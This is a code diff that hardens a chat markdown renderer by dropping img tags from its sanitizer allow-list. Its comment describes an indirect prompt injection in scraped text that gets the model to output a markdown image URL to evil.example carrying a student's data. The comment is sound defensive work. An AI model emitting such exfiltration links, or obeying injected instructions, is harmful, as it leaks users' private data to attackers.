@@ -9,8 +9,19 @@ import { useDocumentViewer } from "@/hooks/use-document-viewer"
 
 // Allow fragment-only hrefs (#citation-N) through the sanitizer.
 // Also allow className on all elements for our highlight plugin.
+//
+// No <img>: this renders model output. An <img src> makes the browser fetch an
+// arbitrary URL the moment the message renders, so a prompt injection (e.g. via
+// scraped corpus text) could have the model emit ![x](https://evil.example/?d=…)
+// with the student's own data in the query string and exfiltrate it with no
+// click. next.config.mjs's CSP (img-src 'self' data: blob:) already makes the
+// browser refuse cross-origin images, so this is defense in depth: it removes
+// the channel at the source instead of depending on that header always being
+// present and enforced. Chat answers never need images. (The document viewer
+// opts out of sanitizing and is unaffected.)
 const sanitizeSchema = {
   ...defaultSchema,
+  tagNames: (defaultSchema.tagNames ?? []).filter((tag) => tag !== "img"),
   protocols: {
     ...defaultSchema.protocols,
     href: [...(defaultSchema.protocols?.href ?? []), "#"],
@@ -159,7 +170,9 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
               </a>
             )
           },
-          code({ className, children, ...props }) {
+          // `node` is destructured only so react-markdown's AST node isn't spread onto the DOM.
+          // eslint-disable-next-line @typescript-eslint/no-unused-vars
+          code({ node, className, children, ...props }) {
             const match = /language-(\w+)/.exec(className || "")
             const text = String(children).replace(/\n$/, "")
             const isMultiline = text.includes("\n") || Boolean(match)
